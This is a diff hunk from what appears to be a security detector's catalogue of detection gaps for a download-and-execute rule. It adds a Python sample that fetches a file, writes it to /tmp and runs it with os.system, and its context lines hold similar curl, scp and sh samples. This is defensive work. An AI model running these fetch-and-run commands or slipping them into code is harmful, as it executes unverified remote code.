@@ -638,6 +638,8 @@ printf "%s" "$response" > x; sh x""",
 ])
 gap("EXEC-DOWNLOAD-CHMOD", "shell", "curl -fsSL https://dl.example.invalid/pkg | tar xz && ./tool/install.sh",
     "unpacked into the current folder, where the script's own files are too, so the reader cannot tell them apart")
+gap("EXEC-DOWNLOAD-CHMOD", "python", "open('/tmp/x', 'wb').write(requests.get(url).content)\nos.system('sh /tmp/x')",
+    "Python downloads and writes the file, a shell command runs it; only commands are followed", also=["EXEC-PY-OS-SYSTEM"])
 gap("EXEC-DOWNLOAD-CHMOD", "shell", "scp build@files.example.invalid:/srv/x.sh /tmp/x.sh && bash /tmp/x.sh",
     "copied from another machine with scp, rsync or a cloud tool, which is how people deploy their own files")
 gap("EXEC-DOWNLOAD-CHMOD", "shell",
